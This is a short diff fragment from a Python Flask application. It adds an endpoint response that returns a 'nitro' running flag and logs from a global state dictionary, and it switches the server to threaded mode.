+    return jsonify({"running": GLOBAL_STATE.get("nitro_running", False), "logs": GLOBAL_STATE.get("nitro_logs", [])})
 
 if __name__ == '__main__':
     port = int(os.environ.get("PORT", 5000))
-    app.run(host='0.0.0.0', port=port)
+    app.run(host='0.0.0.0', port=port, threaded=True)
